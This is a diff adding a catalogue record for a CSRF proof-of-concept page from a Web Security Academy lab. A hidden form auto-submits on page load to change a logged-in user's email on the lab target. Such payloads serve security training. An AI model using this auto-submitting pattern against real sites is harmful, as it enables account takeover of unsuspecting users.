@@ -1,0 +1,34 @@
+id: wsa/csrf/lab-03/csrf-lab-03.html
+title: csrf-lab-03.html
+category: Payloads
+tool: null
+vuln_class: Csrf
+tags:
+- wsa
+- csrf
+- html
+source_repo: Web-Security-Academy-Series
+source_path: csrf/lab-03/csrf-lab-03.html
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/csrf/lab-03/csrf-lab-03.html
+source_license: GPL-3.0-or-later
+upstream_hash: 24cd42e2243be97515e8054579fe003f1b9335f2726d6476d108a3c82efa8287
+ingest_hash: d832e79eeaff5aafacc16f4c5ea8e000244c715cf26155e92fe25d62abadf270
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  # csrf-lab-03.html
+
+  ```html
+  <html>
+      <body>
+          <h1>Hello World!</h1>
+          <iframe style="display:none" name="csrf-iframe"></iframe>
+          <form action="https://target-acc61fc61e3d7e1e800e3f9d001500fa.web-security-academy.net/my-account/change-email" method="post" id="csrf-form" target="csrf-iframe">
+          <input type="hidden" name="email" value="test5@test.ca">
+          </form>
+
+          <script>document.getElementById("csrf-form").submit()</script>
+      </body>
+  </html>
+  ```
